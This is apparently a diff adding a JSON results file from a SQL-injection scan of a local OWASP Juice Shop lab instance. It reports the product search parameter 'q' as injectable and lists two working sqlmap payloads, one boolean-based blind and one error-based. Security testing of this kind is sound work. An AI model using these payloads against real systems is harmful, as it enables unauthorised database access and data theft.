@@ -1,0 +1,30 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:3000",
+  "endpoints_found": 1,
+  "discovery": "crawl",
+  "vulnerable_endpoints": [
+    "/rest/products/search (parameter q)"
+  ],
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "juiceshop",
+  "risk_level": "critical",
+  "endpoints_tested": 1,
+  "test_results": [
+    {
+      "url": "http://localhost:3000/rest/products/search",
+      "param": "q",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: q=a%' AND 8230=8230 AND 'xsKV%'='xsKV",
+        "Type: error-based",
+        "Payload: q=a%' AND 8669=JSON_EXTRACT(CHAR(123,125),CHAR(113,107,112,112,113)||(SELECT (CASE WHEN (8669=8669) THEN 1 ELSE 0 END))||CHAR(113,98,120,118,113)) AND 'tbjB%'='tbjB"
+      ]
+    }
+  ],
+  "note": "POST endpoints (e.g. login) are not tested by this tool yet"
+}
